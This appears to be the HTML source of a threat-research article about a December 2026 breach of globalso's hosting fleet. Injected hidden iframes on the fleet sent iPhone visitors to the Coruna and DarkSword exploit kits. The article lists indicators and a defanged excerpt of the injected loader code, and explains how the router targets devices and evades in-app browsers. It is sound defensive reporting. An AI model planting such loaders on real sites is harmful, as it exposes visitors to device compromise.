@@ -1,0 +1,491 @@
+<!DOCTYPE html><html lang="en-CA"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="theme-color" content="#fdf8ed"><title>Globalso breach drives 5,918-host iOS exploit campaign | Ohey</title><meta name="description" content="A breach of globalso's hosting fleet on 2 December 2026 wrote hidden Coruna and DarkSword iOS exploit frames onto 5,693 servers across a 5,918-host campaign."><meta name="robots" content="index, follow, max-image-preview:large"><link rel="canonical" href="https://ohey.ca/research/globalso-zmli-ios-exploit-breach/"><link rel="icon" href="/favicon.ico" sizes="48x48"><link rel="icon" type="image/png" sizes="192x192" href="/assets/ohey-signal-192.png"><link rel="icon" type="image/svg+xml" sizes="any" href="/assets/ohey-signal.svg"><link rel="alternate" type="application/rss+xml" title="Ohey research" href="/research/rss.xml"><link rel="alternate" type="application/rss+xml" title="Ohey web threats" href="/threats/rss.xml"><link rel="preload" href="/fonts/dm-sans-latin.woff2" as="font" type="font/woff2" crossorigin><meta property="og:type" content="article"><meta property="article:published_time" content="2026-12-11"><meta property="article:modified_time" content="2026-12-13"><meta property="og:site_name" content="Ohey"><meta property="og:locale" content="en_CA"><meta property="og:title" content="Globalso breach drives 5,918-host iOS exploit campaign | Ohey"><meta property="og:description" content="A breach of globalso's hosting fleet on 2 December 2026 wrote hidden Coruna and DarkSword iOS exploit frames onto 5,693 servers across a 5,918-host campaign."><meta property="og:url" content="https://ohey.ca/research/globalso-zmli-ios-exploit-breach/"><meta property="og:image" content="https://ohey.ca/research/globalso-zmli-ios-exploit-breach/social.jpg"><meta property="og:image:type" content="image/jpeg"><meta property="og:image:width" content="1200"><meta property="og:image:height" content="630"><meta property="og:image:alt" content="Five cream and lavender paper server cabinets stacked with layered paper cache cards on the left and a lavender-and-amber paper relay tower behind them on the right, sending purple paper ribbons into a central junction box that splits into two tracks entering a paper smartphone on a warm cream paper background."><meta name="twitter:card" content="summary_large_image"><meta name="twitter:title" content="Globalso breach drives 5,918-host iOS exploit campaign | Ohey"><meta name="twitter:description" content="A breach of globalso's hosting fleet on 2 December 2026 wrote hidden Coruna and DarkSword iOS exploit frames onto 5,693 servers across a 5,918-host campaign."><meta name="twitter:image" content="https://ohey.ca/research/globalso-zmli-ios-exploit-breach/social.jpg"><meta name="twitter:image:alt" content="Five cream and lavender paper server cabinets stacked with layered paper cache cards on the left and a lavender-and-amber paper relay tower behind them on the right, sending purple paper ribbons into a central junction box that splits into two tracks entering a paper smartphone on a warm cream paper background."><script type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://ohey.ca/#organization","name":"Ohey","url":"https://ohey.ca/","description":"Evidence-backed web threat intelligence feeds, firewall blocklists, exact-name DNS RPZ, live honeypot telemetry, API and analyst portal.","logo":{"@type":"ImageObject","url":"https://ohey.ca/assets/ohey-signal-192.png","width":192,"height":192},"email":"hey@ohey.ca","founder":{"@type":"Person","@id":"https://ohey.ca/research/authors/kirk/#person","name":"Matt Kirkland","url":"https://ohey.ca/research/authors/kirk/"},"contactPoint":[{"@type":"ContactPoint","contactType":"Customer support","email":"hey@ohey.ca"},{"@type":"ContactPoint","contactType":"Privacy inquiries","email":"privacy@rogueinc.org"}],"parentOrganization":{"@type":"Organization","name":"Rogue Infosec Inc.","url":"https://www.rogueinc.org/","address":{"@type":"PostalAddress","streetAddress":"2967 Dundas St. W. #1644","addressLocality":"Toronto","addressRegion":"ON","postalCode":"M6P 1Z2","addressCountry":"CA"}}},{"@type":"WebSite","@id":"https://ohey.ca/#website","name":"Ohey","url":"https://ohey.ca/","inLanguage":"en-CA","publisher":{"@id":"https://ohey.ca/#organization"},"about":{"@id":"https://ohey.ca/#organization"}},{"@type":"WebPage","@id":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/#webpage","url":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/","name":"Globalso breach drives 5,918-host iOS exploit campaign | Ohey","description":"A breach of globalso's hosting fleet on 2 December 2026 wrote hidden Coruna and DarkSword iOS exploit frames onto 5,693 servers across a 5,918-host campaign.","inLanguage":"en-CA","isPartOf":{"@id":"https://ohey.ca/#website"},"publisher":{"@id":"https://ohey.ca/#organization"},"breadcrumb":{"@id":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://ohey.ca/"},{"@type":"ListItem","position":2,"name":"Research","item":"https://ohey.ca/research/"},{"@type":"ListItem","position":3,"name":"Globalso breach drives 5,918-host iOS exploit campaign","item":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/"}]}]}</script><!-- A file in <head>, so the page first paints in the chosen theme; the /docs/ CSP allows no inline script. --><script src="/assets/theme.js"></script><script type="application/ld+json">{"@context":"https://schema.org","@type":"Article","@id":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/#article","headline":"Globalso breach drives 5,918-host iOS exploit campaign","description":"A breach of globalso's hosting fleet on 2 December 2026 wrote hidden Coruna and DarkSword iOS exploit frames onto 5,693 servers across a 5,918-host campaign.","inLanguage":"en-CA","articleSection":"iOS exploit kits","datePublished":"2026-12-11","dateModified":"2026-12-13","author":{"@type":"Person","@id":"https://ohey.ca/research/authors/kirk/#person","name":"Matt Kirkland","url":"https://ohey.ca/research/authors/kirk/"},"publisher":{"@id":"https://ohey.ca/#organization"},"mainEntityOfPage":{"@id":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/#webpage"},"image":[{"@type":"ImageObject","url":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/hero.webp","width":1536,"height":1024},{"@type":"ImageObject","url":"https://ohey.ca/research/globalso-zmli-ios-exploit-breach/social.jpg","width":1200,"height":630}]}</script><style>@font-face{font-family:DM Sans;font-style:normal;font-weight:400 700;font-display:swap;src:url(/fonts/dm-sans-latin-ext.woff2)format("woff2");unicode-range:U+100-2BA,U+2BD-2C5,U+2C7-2CC,U+2CE-2D7,U+2DD-2FF,U+304,U+308,U+329,U+1D00-1DBF,U+1E00-1E9F,U+1EF2-1EFF,U+2020,U+20A0-20AB,U+20AD-20C0,U+2113,U+2C60-2C7F,U+A720-A7FF}@font-face{font-family:DM Sans;font-style:normal;font-weight:400 700;font-display:swap;src:url(/fonts/dm-sans-latin.woff2)format("woff2");unicode-range:U+??,U+131,U+152-153,U+2BB-2BC,U+2C6,U+2DA,U+2DC,U+304,U+308,U+329,U+2000-206F,U+20AC,U+2122,U+2191,U+2193,U+2212,U+2215,U+FEFF,U+FFFD}
+</style><link rel="stylesheet" href="/_astro/Layout.jcPVp7mc.css"><link rel="stylesheet" href="/_astro/research.eaAPALJp.css"></head><body><header class="site-header wrap" id="top"><a class="skip-link" href="#main">Skip to content</a> <a class="logo" href="/"><span class="logo-word">ohey.</span> <span class="logo-sub">Threat Intelligence</span><span class="visually-hidden"> home</span></a> <nav aria-label="Main navigation"><details class="nav-dropdown" data-nav-dropdown><summary>Products<svg viewBox="0 0 20 20" aria-hidden="true"><path d="M5 8l5 5 5-5"></path></svg></summary><div class="nav-panel"><a class="nav-panel-overview" href="/products/"><span class="nav-item-title">All products</span><span class="nav-item-desc">Feeds, captured evidence, honeypots and the analyst portal</span></a><a href="/products/blocklists/"><span class="nav-item-title">Blocklists and RPZ</span><span class="nav-item-desc">Hourly firewall blocklists, honeypot exploit IPs and exact-name DNS RPZ</span></a><a href="/products/threat-intelligence/"><span class="nav-item-title">Threat intelligence and API</span><span class="nav-item-desc">Captured scripts, host profiles, verified feed, STIX/TAXII, CVEs and MCP</span></a><a href="/products/scanner/"><span class="nav-item-title">Analyst portal</span><span class="nav-item-desc">Infection walkthroughs, exact-span code viewer, investigations and trackers</span></a><a href="/products/honeypots/"><span class="nav-item-title">Honeypot telemetry</span><span class="nav-item-desc">Live regional exploit sensors, CVE mapping and noise-filtered blocklist IPs</span></a><a class="nav-panel-foot" href="/docs/">API and MCP documentation</a></div></details> <details class="nav-dropdown" data-nav-dropdown><summary class="nav-active">Research<svg viewBox="0 0 20 20" aria-hidden="true"><path d="M5 8l5 5 5-5"></path></svg></summary><div class="nav-panel"><a href="/research/"><span class="nav-item-title">Articles and reports</span><span class="nav-item-desc">Campaign investigations and monthly web threat reports</span></a><a href="/threats/"><span class="nav-item-title">Web threats</span><span class="nav-item-desc">Tracked attack techniques and malware kits</span></a><a href="/threats/clickfix/commands/"><span class="nav-item-title">ClickFix command tracker</span><span class="nav-item-desc">Decoded lure commands from active sites</span></a><a href="/threats/etherhiding/contracts/"><span class="nav-item-title">EtherHiding contract tracker</span><span class="nav-item-desc">Smart contracts and DNS TXT payload pointers</span></a></div></details> <a href="/pricing/">Pricing</a> <a href="/contact/">Contact</a></nav> <div class="header-actions"><a class="header-portal" href="/portal/">Portal</a> <a class="header-cta" href="/trial/?plan=ti">Evaluate Ohey</a> <button type="button" class="theme-toggle" data-theme-toggle aria-label="Switch to the dark theme"><svg class="theme-moon" viewBox="0 0 20 20" aria-hidden="true"><path d="M16.5 11.5A7 7 0 0 1 8.5 3.5a7 7 0 1 0 8 8z"></path></svg><svg class="theme-sun" viewBox="0 0 20 20" aria-hidden="true"><circle cx="10" cy="10" r="3.5"></circle><path d="M10 2v2M10 16v2M2 10h2M16 10h2M4.3 4.3l1.5 1.5M14.2 14.2l1.5 1.5M4.3 15.7l1.5-1.5M14.2 5.8l1.5-1.5"></path></svg></button> <details class="menu" data-nav-dropdown><summary>Menu</summary><nav aria-label="Menu"><a class="menu-cta" href="/trial/?plan=ti">Evaluate Ohey</a> <span class="menu-group">Products</span><a href="/products/">All products</a> <a href="/products/blocklists/">Blocklists and RPZ</a> <a href="/products/threat-intelligence/">Threat intelligence and API</a> <a href="/products/scanner/">Analyst portal</a> <a href="/products/honeypots/">Honeypot telemetry</a> <span class="menu-group">Research</span><a href="/research/">Articles and reports</a> <a href="/threats/">Web threats</a> <a href="/threats/clickfix/commands/">ClickFix command tracker</a> <a href="/threats/etherhiding/contracts/">EtherHiding contract tracker</a> <span class="menu-group">More</span><a href="/pricing/">Pricing</a> <a href="/portal/">Portal sign-in</a> <a href="/docs/">API docs</a> <a href="/about/">About Ohey</a> <a href="/contact/">Contact</a></nav></details></div></header><main id="main"><article class="rs-page"><div class="rs-hero rs-hero-art wrap"><div><nav class="rs-breadcrumb" aria-label="Breadcrumb"><a href="/">Home</a><span aria-hidden="true">/</span><a href="/research/">Research</a><span aria-hidden="true">/</span><a href="/threats/ios-exploits/">iOS exploit kits</a></nav><h1>Globalso breach drives 5,918-host iOS exploit campaign</h1><p class="rs-summary">On 2 December 2026, an attacker began writing a hidden iPhone exploit frame into cached customer pages and nginx error files across 5,693 hosts belonging to export site builder globalso. A shared globalso CDN script also turned up poisoned by 6 December, pushing the campaign, tracked by its Z.M.LI routing code, to 5,918 affected hosts serving the Coruna and DarkSword exploit kits. On 11 December, half of a 400-host sample remained infected and the exploit servers stayed live.</p><p class="rs-byline">By <a href="/research/authors/kirk/">Kirk</a>. Published <time datetime="2026-12-11">11 December 2026</time>, updated <time datetime="2026-12-13">13 December 2026</time>.</p></div><img src="/research/globalso-zmli-ios-exploit-breach/hero.webp" srcset="/research/globalso-zmli-ios-exploit-breach/hero-768.webp 768w, /research/globalso-zmli-ios-exploit-breach/hero.webp 1536w" sizes="(max-width: 1000px) calc(100vw - 40px), 615px" alt="Five cream and lavender paper server cabinets stacked with layered paper cache cards on the left and a lavender-and-amber paper relay tower behind them on the right, sending purple paper ribbons into a central junction box that splits into two tracks entering a paper smartphone on a warm cream paper background." width="1536" height="1024" fetchpriority="high"></div><div class="wrap"><table class="rs-table rs-facts"><tbody><tr><th scope="row">Affected hosts</th><td>5,918 hosts on channel Z.M.LI (5,693 on globalso servers, 2,305 bare IPs)</td></tr><tr><th scope="row">Active window</th><td>First server hit visible at 01:49 UTC on 2 December 2026; live at 13:41 UTC on 11 December 2026</td></tr><tr><th scope="row">Router</th><td>qd.scriptcachehub[.]com/channel/Z.M.LI/weifile/weifile.html</td></tr><tr><th scope="row">Injected CDN script</th><td>ecdn6.globalso[.]com/upload/m/file/2024-09/6-btn-1.js (1,093 bytes, loaded by 1,316 hosts)</td></tr><tr><th scope="row">Status on 11 December</th><td>200 of 400 sampled hosts still injected; routers and operator console live</td></tr></tbody></table></div><div class="rs-article-layout wrap"><div class="rs-guide-main"><details class="rs-toc-mobile"><summary>On this page</summary><nav aria-label="On this page"><ul><li><a href="#key-takeaways">Key takeaways</a></li><li><a href="#timeline">Timeline</a></li><li><a href="#how-the-compromise-happened">How the compromise happened</a></li><li><a href="#technical-analysis">Technical analysis</a></li><li><a href="#impact">Impact</a></li><li><a href="#indicators-of-compromise-iocs">Indicators of compromise (IOCs)</a></li></ul></nav></details><div class="rs-body"><h2 id="key-takeaways">Key takeaways</h2>
+<ul>
+<li>Starting on 2 December 2026, an attacker wrote hidden iOS exploit frames into cached customer pages and nginx error files across the hosting fleet of Chinese export site builder globalso. By 11 December the campaign, tracked under routing code <code>Z.M.LI</code>, reached 5,918 affected hosts, 5,693 of them on globalso's servers.</li>
+<li>Between 2 and 6 December, a shared globalso CDN script (<code>6-btn-1.js</code>) was also replaced at its origin, creating a second delivery path. In all, 1,316 <code>Z.M.LI</code> hosts loaded the poisoned script.</li>
+<li>The hidden frame loads <code>qd.scriptcachehub[.]com/channel/Z.M.LI/weifile/weifile.html</code>, which routes iPhones below iOS 18 to the <a href="/threats/ios-exploits/coruna/">Coruna</a> exploit kit and iOS 18 phones to <a href="/threats/ios-exploits/darksword/">DarkSword</a>. Visitors inside in-app browsers are pushed out to Safari through <code>x-safari-https://</code> links.</li>
+<li>Cleanup stayed partial on 11 December 2026: 200 of 400 randomly sampled hosts still served injected pages, including 89 of 91 sampled customer websites at globalso's largest host, EGIHosting. The exploit routers, operator console and poisoned CDN script all stayed live.</li>
+</ul>
+<p>Between 2 and 11 December 2026, an iOS exploit campaign hit 5,918 hosts, 96% of them on servers run by Chinese export site builder globalso. Each affected page injects a hidden frame pointing to an exploit router under the campaign channel code <code>Z.M.LI</code>. That router sends iPhone visitors to either the <a href="/threats/ios-exploits/coruna/">Coruna</a> or <a href="/threats/ios-exploits/darksword/">DarkSword</a> exploit kit. A poisoned globalso CDN script (<code>6-btn-1.js</code>) made the incident look at first like a single modified file, yet archived responses show the attacker had already breached globalso's hosting servers and written the injection directly into customer site files before the CDN script changed.</p>
+<p>Everything below comes from our scans, live rescans, web indexes, public scan archives, passive DNS and registration records collected up to 13:41 UTC on 11 December 2026.</p>
+<h2 id="timeline">Timeline</h2>
+<p>The table combines registration records, web index timestamps, public scan archives and our own scans:</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Time (UTC)</th>
+<th scope="col">Event</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Time (UTC)">2026-10-19</td>
+<td data-label="Event">Earlier router domain <code>typescripthub[.]com</code> registered at WebNic</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-11-17</td>
+<td data-label="Event">Operator's earlier router <code>qd.typescripthub[.]com</code> first observed serving the kit (channel <code>F.X.OG</code>)</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-11-27</td>
+<td data-label="Event">Active router domain <code>scriptcachehub[.]com</code> registered at Dynadot; TLS certificate issued for <code>186.241.66[.]37</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-11-29</td>
+<td data-label="Event">Compromised Korean site <code>kimgoontv[.]com</code> serves <code>qd.typescripthub[.]com</code> on channel <code>G.W.IR</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-01</td>
+<td data-label="Event">First public scan records the operator login console at <code>scriptcachehub[.]com/adm/login</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-02 01:49</td>
+<td data-label="Event">Earliest injected HTTP response appears in web indexes (<code>203.8.201[.]67</code>), followed between 02:21 and 04:26 UTC by globalso's largest server blocks at EGIHosting</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-02 04:47</td>
+<td data-label="Event">Last clean 628-byte copy of <code>6-btn-1.js</code> archived on <code>ecdn6.globalso[.]com</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-02 09:48</td>
+<td data-label="Event">Earliest <code>Z.M.LI</code> page archived in public scan logs</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-06 08:51</td>
+<td data-label="Event">First injected 1,093-byte <code>6-btn-1.js</code> archived on <code>ecdn6.globalso[.]com</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-08 02:04</td>
+<td data-label="Event">Last injected EGIHosting error page seen in web indexes; regenerated customer cache files start appearing clean</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-08</td>
+<td data-label="Event"><code>kimgoontv[.]com</code> swaps its injection to <code>qd.scriptcachehub[.]com</code> on channel <code>Z.M.LI</code></td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-10</td>
+<td data-label="Event">First 400-host browser rescan checks cleanup across sampled <code>Z.M.LI</code> hosts</td>
+</tr>
+<tr>
+<td data-label="Time (UTC)">2026-12-11 13:41</td>
+<td data-label="Event">400-host raw HTTP rescan finds 200 injected; routers, DarkSword frame, console and CDN script remain live</td>
+</tr>
+</tbody>
+</table>
+<h2 id="how-the-compromise-happened">How the compromise happened</h2>
+<p>Globalso is an export-business website builder operated by Chuangmao Technology (Shenzhen) Group, with its technical headquarters in Chengdu. Its main site, <code>www.globalso.com</code>, stayed clean in every stored response and carried no security notice when checked on 11 December 2026.</p>
+<p>The first injected HTTP response carrying the <code>Z.M.LI</code> exploit frame appeared in web indexes at 01:49 UTC on 2 December 2026, followed within three hours by entire hosting blocks at EGIHosting. Across the 5,918 hosts tracked on channel <code>Z.M.LI</code>, 5,693 (96%) sit on globalso's hosting fleet. More than four-fifths run at two providers, EGIHosting (3,019 hosts) and Tencent Cloud (1,849), with the rest spread across H4Y Technologies (184), Alibaba US (135), Vault Host (130), HostPapa (126), Enzu (89), Alibaba CN (75) and smaller networks.</p>
+<p>Direct server access shows up first on hosts that run no website software at all. Out of 5,918 affected hosts, 2,305 are bare IP addresses, and 1,879 return only nginx error or redirect pages (404, 403, 410, 301 and 400) with the exploit script appended. The exact same 824-byte injected 404 page sits unchanged across 341 IP addresses at EGIHosting, H4Y Technologies and Tencent Cloud, alongside identical injected 410 pages on 240 EGIHosting addresses and 403 pages on 149. Those shared error files match the ones served by globalso's own preview subdomains byte for byte. Together with globalso page markers, they tie 5,177 hosts directly to the platform, and 516 more share an IP address with those hosts.</p>
+<p>Globalso's own infrastructure carries the same writes. Its demo and test hosts (<code>demosite3.</code>, <code>japan.</code> and <code>v6test.globalso[.]com</code>), eight customer preview subdomains such as <code>9q2tf4.globalso[.]com</code>, and three hosts on its related <code>goodao[.]net</code> domain all serve the injection. On the same fleet IP addresses, 327 suspended or freshly created customer domains show default pages from BT Panel (a Chinese web server control panel) with the snippet appended. Inside active customer sites, static HTML pages generated by globalso's caching layer carry the injected tag stacked up to 12 times in one file, which happens when a file-writing script runs repeatedly without checking whether the tag is already there. On Vault Host and HostPapa, 241 addresses return the exact same injected customer page down to an identical globalso cache timestamp from 14 February 2023, pointing back to a single compromised origin.</p>
+<p>Non-globalso tenants sharing a front-end address were untouched. On <code>43.135.137[.]172</code>, a shared Tencent Cloud IP hosting 5,383 domains including 299 injected globalso sites, 147 sampled non-globalso domains returned zero injections and no globalso page markers.</p>
+<p>A second delivery path opened between 2 and 6 December when the attacker replaced a shared globalso CDN script, <code>/upload/m/file/2024-09/6-btn-1.js</code>, at its origin. Archived copies from <code>ecdn6.globalso[.]com</code> still returned the clean 628-byte script at 04:47 UTC on 2 December, three hours after the first server pages turned hostile, and then served a 1,093-byte injected copy from 08:51 UTC on 6 December. Three CDN hostnames (<code>ecdn6.globalso[.]com</code>, <code>ecdn6-nc.globalso[.]com</code> and <code>file.cdnfile[.]io</code>) pull that file from the same origin. When we appended a random query string on 11 December to bypass edge caching, 30 of 30 fetches from each of the three hosts returned the injected script, even though <code>ecdn6-nc.globalso[.]com</code> still served the cached clean copy to most plain requests. In all, 1,316 <code>Z.M.LI</code> hosts loaded the poisoned CDN file in their matching scan.</p>
+<figure><img src="/research/globalso-zmli-ios-exploit-breach/globalso-zmli-delivery-routes.webp" width="1400" height="720" alt="Three-column flow diagram showing Route 1 (5,693 globalso servers injected in cache files and error pages from 2 Dec 01:49 UTC) and Route 2 (1,316 hosts loading 6-btn-1.js, seen poisoned from 6 Dec) feeding the qd.scriptcachehub[.]com Z.M.LI weifile.html router, which splits visitors below iOS 18 to Coruna's stock index.js loader and iOS 18.x to aj.scriptcachehub[.]com DarkSword." loading="lazy"><figcaption>Figure 1: How server-side HTML writes and the poisoned 6-btn-1.js origin both feed the Z.M.LI exploit router. Source: Ohey scans, web indexes and public scan archives, 2 to 11 December 2026.</figcaption></figure>
+<h2 id="technical-analysis">Technical analysis</h2>
+<h3 id="stage-1-eight-injected-snippets-load-the-hidden-frame">Stage 1: Eight injected snippets load the hidden frame</h3>
+<p>This breakdown covers the first 3,717 <code>Z.M.LI</code> hosts captured (3,191 stored HTML root pages); the 2,201 hosts added in follow-up sweeps on 11 December are outside this table. Across those stored pages, the injection appears in eight distinct builds that all load the same exploit router, <code>qd.scriptcachehub[.]com/channel/Z.M.LI/weifile/weifile.html</code>. The "First found" column records the earliest date a web index or public scan archive captured that syntax. It is a sighting date and does not pinpoint when the server was first modified:</p>
+<table>
+<thead>
+<tr>
+<th scope="col">Version</th>
+<th scope="col">Behaviour</th>
+<th scope="col">Stored pages</th>
+<th scope="col">First found</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td data-label="Version"><code>v2</code> random token + fallback</td>
+<td data-label="Behaviour"><code>__wf_frame</code>, <code>crypto.getRandomValues</code> token <code>vt=</code>, 8 s top-level fallback redirect</td>
+<td data-label="Stored pages">1,903</td>
+<td data-label="First found">2026-12-03</td>
+</tr>
+<tr>
+<td data-label="Version"><code>__wf_frame</code> ref</td>
+<td data-label="Behaviour">Appends frame with <code>?ref=</code> encoded page URL</td>
+<td data-label="Stored pages">740</td>
+<td data-label="First found">2026-12-02</td>
+</tr>
+<tr>
+<td data-label="Version"><code>wf_frame</code> ref</td>
+<td data-label="Behaviour">Uses <code>wf_frame</code> id; stacked 3 to 12 times in cache files</td>
+<td data-label="Stored pages">117</td>
+<td data-label="First found">2026-12-06</td>
+</tr>
+<tr>
+<td data-label="Version">Static iframe, fixed token</td>
+<td data-label="Behaviour">Hard-coded <code>&lt;iframe src="//qd.../weifile.html?c=Z.M.LI&amp;vt=5f3a9c21"&gt;</code></td>
+<td data-label="Stored pages">337</td>
+<td data-label="First found">2026-12-04</td>
+</tr>
+<tr>
+<td data-label="Version">Static iframe <code>ref=x</code></td>
+<td data-label="Behaviour">Hard-coded <code>&lt;iframe id="__wf_frame" ...?ref=x&gt;</code></td>
+<td data-label="Stored pages">131</td>
+<td data-label="First found">2026-12-03</td>
+</tr>
+<tr>
+<td data-label="Version">CDN style</td>
+<td data-label="Behaviour">2.5 s <code>setTimeout</code>, joins <code>["qd","scriptcachehub","com"]</code></td>
+<td data-label="Stored pages">115 inline (+ <code>6-btn-1.js</code>)</td>
+<td data-label="First found">2026-12-02</td>
+</tr>
+<tr>
+<td data-label="Version">Channel ID</td>
+<td data-label="Behaviour">Uses <code>id="__wf_Z.M.LI"</code> on site pages</td>
+<td data-label="Stored pages">19</td>
+<td data-label="First found">2026-12-02</td>
+</tr>
+<tr>
+<td data-label="Version">CDN style, no delay</td>
+<td data-label="Behaviour">Array-joined host with <code>setTimeout</code> removed</td>
+<td data-label="Stored pages">1</td>
+<td data-label="First found">2026-12-10</td>
+</tr>
+</tbody>
+</table>
+<p>Apart from the <code>&lt;script&gt;</code> wrapper tags, the JavaScript appended to the clean 628-byte <code>6-btn-1.js</code> matches the inline "CDN style" snippet character for character. That match ties the server-side file writes and the later CDN swap to the same generator.</p>
+<p>The most common version (<code>v2</code>, found on 1,903 stored pages) creates a one-pixel iframe off-screen at <code>left:-1000px</code> and attaches an eight-second fallback timer. Below is a defanged excerpt:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="javascript"><code><span class="line"><span style="color:#F97583">var</span><span style="color:#E1E4E8"> f</span><span style="color:#F97583">=</span><span style="color:#E1E4E8">d.</span><span style="color:#B392F0">createElement</span><span style="color:#E1E4E8">(</span><span style="color:#9ECBFF">"iframe"</span><span style="color:#E1E4E8">);</span></span>
+<span class="line"><span style="color:#E1E4E8">f.id</span><span style="color:#F97583">=</span><span style="color:#9ECBFF">"__wf_frame"</span><span style="color:#E1E4E8">;</span></span>
+<span class="line"><span style="color:#E1E4E8">f.loading</span><span style="color:#F97583">=</span><span style="color:#9ECBFF">"eager"</span><span style="color:#E1E4E8">;</span></span>
+<span class="line"><span style="color:#E1E4E8">f.src</span><span style="color:#F97583">=</span><span style="color:#9ECBFF">"hxxps://qd.scriptcachehub[.]com/channel/Z.M.LI/weifile/weifile.html?c=Z.M.LI&amp;vt="</span><span style="color:#F97583">+</span><span style="color:#E1E4E8">vt;</span></span>
+<span class="line"><span style="color:#E1E4E8">f.style.cssText</span><span style="color:#F97583">=</span><span style="color:#9ECBFF">"position:fixed;top:0;left:-1000px;width:1px;height:1px;opacity:0;"</span><span style="color:#E1E4E8">;</span></span>
+<span class="line"><span style="color:#B392F0">setTimeout</span><span style="color:#E1E4E8">(</span><span style="color:#F97583">function</span><span style="color:#E1E4E8">(){</span><span style="color:#F97583">if</span><span style="color:#E1E4E8">(</span><span style="color:#F97583">!</span><span style="color:#E1E4E8">ok)location.href</span><span style="color:#F97583">=</span><span style="color:#E1E4E8">f.src},</span><span style="color:#79B8FF">8000</span><span style="color:#E1E4E8">);</span></span></code></pre>
+<p>When the iframe loads, it posts a <code>wf_ok</code> message back to the parent page. Receiving that message cancels the eight-second timer so desktop and non-targeted visitors stay on the normal store page. If the frame fails to load or is blocked before eight seconds are up, the timer redirects the whole browser tab straight to the router.</p>
+<h3 id="stage-2-the-weifilehtml-router-splits-iphones-by-ios-version">Stage 2: The weifile.html router splits iPhones by iOS version</h3>
+<p>Once <code>qd.scriptcachehub[.]com/channel/Z.M.LI/weifile/weifile.html</code> (4,272 bytes) loads, it posts <code>wf_ok</code> to the parent window and reads the iOS version from the browser user agent to route each device:</p>
+<ul>
+<li><strong>Below iOS 18 (or unmatched user agent):</strong> loads <code>index.js</code> (47,726 bytes), a stock <a href="/threats/ios-exploits/coruna/">Coruna</a> stage loader.</li>
+<li><strong>iOS 18.x:</strong> hands off to <code>hxxps://aj.scriptcachehub[.]com/next-chain/frame.html?c=&lt;channel&gt;&amp;vt=&lt;token&gt;</code>, which runs <a href="/threats/ios-exploits/darksword/">DarkSword</a> (<code>rce_loader.js</code>, <code>pe_worker.js</code> and <code>config.js</code>). Source comments state the channel code and random visit token are forwarded to the post-exploitation beacon for channel attribution.</li>
+<li><strong>iOS 19 and later:</strong> stops without serving an exploit stage.</li>
+</ul>
+<p>Comments in the iOS 18 routing code explain why the kit refuses to run inside in-app browsers: over a two-day run, all 96 sandbox-escape hits came from Safari and zero succeeded inside embedded WebViews. When a visitor arrives from WeChat, Alipay, Facebook, Instagram, Chrome on iOS, LINE or Twitter, the router rewrites the landing URL with the <code>x-safari-https://</code> scheme to push the page open in Safari.</p>
+<p>The <code>weifile.html</code> router and 47,726-byte <code>index.js</code> loader are stock kit files sold to multiple buyers, so a matching <code>index.js</code> hash identifies the exploit kit alone. Since 13 October 2026, our captures have recorded the exact same <code>index.js</code> file on more than 120 router hosts and roughly 150 channel codes, including a separate <a href="/research/coruna-darksword-philippine-casino-network/">3,821-site Philippine casino operation</a>. Other operators also keep the kit's default <code>qd.</code>, <code>aj.</code> and <code>adm.</code> subdomain layout. What isolates this operator's infrastructure is the hard-coded iOS 18 back end, <code>aj.scriptcachehub[.]com</code>.</p>
+<h3 id="operator-routers-admin-console-and-look-alike-lures">Operator routers, admin console and look-alike lures</h3>
+<p>Before moving to <code>scriptcachehub[.]com</code> (registered 27 November at Dynadot), the same operator ran an earlier router at <code>qd.typescripthub[.]com</code> (registered 19 October at WebNic). Both domains use the Cloudflare nameservers <code>chad</code> and <code>nadia</code>, though those nameservers also sit on 409 unrelated clean domains and do not establish a link on their own. The operational link is the shared writer swapping injections on the same compromised pages: on <code>kimgoontv[.]com</code>, a <code>typescripthub</code> channel <code>G.W.IR</code> snippet captured on 29 November was replaced by a <code>scriptcachehub</code> <code>Z.M.LI</code> snippet by 8 December.</p>
+<p>Both router servers (<code>186.241.66[.]37</code> for <code>scriptcachehub[.]com</code> and <code>103.112.97[.]105</code> for <code>typescripthub[.]com</code>) sit on AROSSCLOUD (AS400619), a hosting provider that also carries unrelated phishing and other kit operators. Those same two addresses host 19 randomly named 15-character <code>.icu</code> domains (such as <code>ca4p13b0iulw24y[.]icu</code>) that all serve one identical 4,904-byte DarkSword <code>/next-chain/frame.html</code> file.</p>
